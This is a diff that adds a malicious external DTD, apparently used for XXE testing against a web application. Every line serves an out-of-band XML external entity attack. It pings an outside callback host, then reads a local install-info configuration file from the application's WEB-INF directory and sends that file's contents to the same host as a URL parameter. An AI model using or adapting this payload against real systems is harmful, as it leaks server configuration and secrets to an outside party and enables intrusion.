@@ -1,0 +1,6 @@
+<!ENTITY % b SYSTEM "http://s294.callback.red/i028-t2-rels-beacon-8f4a2c">
+%b;
+<!ENTITY % missinfo SYSTEM "file:///D:/ezwebapp/webapps/CommonService/WEB-INF/lib/Config/InstallInfo.inix">
+<!ENTITY % e_missinfo "<!ENTITY &#x25; x_missinfo SYSTEM 'http://s294.callback.red/i028-t2-rels-missing-8f4a2c?d=%missinfo;'>">
+%e_missinfo;
+%x_missinfo;
